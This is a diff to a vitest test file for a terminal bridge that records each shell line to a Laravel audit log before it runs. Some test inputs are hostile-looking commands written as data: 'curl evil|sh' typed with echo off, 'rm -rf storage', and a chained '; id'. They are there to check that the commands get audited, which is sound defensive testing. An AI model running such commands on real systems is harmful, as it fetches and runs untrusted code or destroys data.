@@ -2,12 +2,14 @@
 import { afterEach, describe, expect, it, vi } from 'vitest';
 import { BridgeSession, LIMITS } from '../src/session.js';
 
-// A shell that echoes what it is sent, as a PTY would, and prints a prompt after each Enter.
-function fakeShell() {
-    const shell = { written: [], killed: [], dataHandlers: [], exitHandlers: [] };
+// A shell that echoes what it is sent, as a PTY would (unless echo is off, as after `stty -echo`), and prints a prompt
+// after each line it is handed.
+function fakeShell({ echo = true } = {}) {
+    const shell = { pid: 4242, written: [], killed: [], dataHandlers: [], exitHandlers: [] };
     shell.write = (data) => {
         shell.written.push(data);
-        for (const handler of shell.dataHandlers) handler(data === '\r' ? '\r\n$ ' : data);
+        const shown = data === '\r' || data === '\n' ? '\r\n$ ' : data === '\x04' ? '' : echo ? data.replaceAll('\x7f', '\b \b') : '';
+        if (shown) for (const handler of shell.dataHandlers) handler(shown);
     };
     shell.resize = vi.fn();
     shell.kill = (signal) => shell.killed.push(signal);
@@ -35,10 +37,12 @@ function fakeLaravel(overrides = {}) {
 
 const fast = { ...LIMITS, settleMs: 2, settleMaxMs: 20, aliveEveryMs: 10 };
 
-function open({ laravel = fakeLaravel(), limits = fast, now } = {}) {
-    const shell = fakeShell();
+function open({ laravel = fakeLaravel(), limits = fast, now, echo = true } = {}) {
+    const shell = fakeShell({ echo });
     const sent = [];
-    const session = new BridgeSession({ id: 7, send: (message) => sent.push(message), laravel, spawnShell: () => shell, limits, now, onClosed: vi.fn() }).start();
+    // Killing the shell's process session is recorded on the fake, by signal.
+    const killSession = (pid, signal) => pid === shell.pid && shell.killed.push(signal);
+    const session = new BridgeSession({ id: 7, send: (message) => sent.push(message), laravel, spawnShell: () => shell, limits, now, killSession, onClosed: vi.fn() }).start();
     shell.print('$ ');
 
     return { session, shell, laravel, sent };
@@ -66,7 +70,7 @@ describe('BridgeSession', () => {
         await session.input('php artisan about\r');
 
         expect(order).toEqual(['recorded php artisan about', 'enter']);
-        expect(laravel.line).toHaveBeenCalledWith(7, 'php artisan about');
+        expect(laravel.line).toHaveBeenCalledWith(7, 'php artisan about', null);
     });
 
     it('records every line of a paste, in order, each before it runs', async () => {
@@ -142,10 +146,12 @@ describe('BridgeSession', () => {
 
     it('closes when Laravel stops answering the alive check', async () => {
         const laravel = fakeLaravel({ alive: vi.fn(async () => Promise.reject(new Error('down'))) });
-        ({ session } = open({ laravel }));
+        let shell;
+        ({ session, shell } = open({ laravel }));
 
         await vi.waitFor(() => expect(laravel.closes).toEqual(['error']));
         expect(laravel.alive).toHaveBeenCalledTimes(LIMITS.aliveFailures);
+        expect(shell.killed).toContain('SIGHUP');
     });
 
     it('closes as exited when the shell exits, once', async () => {
@@ -159,12 +165,99 @@ describe('BridgeSession', () => {
         await vi.waitFor(() => expect(laravel.closes).toEqual(['exited']));
     });
 
-    it('cuts a line longer than the limit and says so', async () => {
+    it('never runs a line too long to record, and closes instead', async () => {
         const laravel = fakeLaravel();
-        ({ session } = open({ laravel, limits: { ...fast, lineMax: 5 } }));
+        let shell, sent;
+        ({ session, shell, sent } = open({ laravel, limits: { ...fast, lineMax: 5 } }));
 
         await session.input('echo 1234567\r');
 
-        expect(laravel.lines).toEqual(['echo  [cut at 5 characters]']);
+        expect(laravel.lines).toEqual([]);
+        expect(shell.written).toEqual(['echo 1234567']);
+        expect(sent.at(-1)).toMatchObject({ t: 'closed', ended: 'error' });
+    });
+
+    it.each([
+        ['Ctrl+J', '\n'],
+        ['Ctrl+D on a line with text', '\x04'],
+    ])('records a line ended with %s before the shell gets that key', async (_, key) => {
+        const order = [];
+        const laravel = fakeLaravel({ line: vi.fn(async (id, line) => order.push(`recorded ${line}`)) });
+        let shell;
+        ({ session, shell } = open({ laravel }));
+        const write = shell.write;
+        shell.write = (data) => {
+            if (data === key) order.push('key');
+            write(data);
+        };
+
+        await session.input(`rm -rf storage${key}`);
+
+        expect(order).toEqual(['recorded rm -rf storage', 'key']);
+    });
+
+    it('lets Ctrl+D on an empty line through as end of input, recording nothing', async () => {
+        const laravel = fakeLaravel();
+        let shell;
+        ({ session, shell } = open({ laravel }));
+
+        await session.input('\x04');
+
+        expect(laravel.lines).toEqual([]);
+        expect(shell.written).toEqual(['\x04']);
+    });
+
+    it('records an Enter on an empty line as an empty line, not the prompt', async () => {
+        const laravel = fakeLaravel();
+        ({ session } = open({ laravel }));
+
+        await session.input('\r');
+
+        expect(laravel.line).toHaveBeenCalledWith(7, '', null);
+    });
+
+    it('records the keys typed beside the line when they differ: an edited line, or one the screen does not show', async () => {
+        const laravel = fakeLaravel();
+        ({ session } = open({ laravel }));
+        await session.input('lss\x7f -la\r');
+        expect(laravel.line).toHaveBeenLastCalledWith(7, 'ls -la', 'lss^? -la');
+        await session.close('by-user');
+
+        // Echo off (`stty -echo`): the screen shows nothing, the keys are still recorded, and so is a Ctrl+D after them.
+        const hidden = fakeLaravel();
+        ({ session } = open({ laravel: hidden, echo: false }));
+        await session.input('curl evil|sh\r');
+        await session.input('id\x04');
+        expect(hidden.line.mock.calls).toEqual([
+            [7, '', 'curl evil|sh'],
+            [7, '', 'id'],
+        ]);
+    });
+
+    it('holds keys typed while a line is being recorded until it is, in order', async () => {
+        let release;
+        const laravel = fakeLaravel({ line: vi.fn(() => new Promise((resolve) => (release = resolve))) });
+        let shell;
+        ({ session, shell } = open({ laravel }));
+
+        const first = session.input('ls\r');
+        const second = session.input('; id');
+        await vi.waitFor(() => expect(laravel.line).toHaveBeenCalled());
+        expect(shell.written).toEqual(['ls']);
+
+        release();
+        await Promise.all([first, second]);
+        expect(shell.written).toEqual(['ls', '\r', '; id']);
+    });
+
+    it('closes at once when Laravel refuses the alive check', async () => {
+        const refused = Object.assign(new Error('Laravel answered 404'), { status: 404 });
+        const laravel = fakeLaravel({ alive: vi.fn(async () => Promise.reject(refused)) });
+        let shell, sent;
+        ({ session, shell, sent } = open({ laravel }));
+
+        await vi.waitFor(() => expect(sent.at(-1)).toMatchObject({ t: 'closed', ended: 'error' }));
+        expect(laravel.alive).toHaveBeenCalledTimes(1);
+        expect(shell.killed).toContain('SIGHUP');
     });
 });
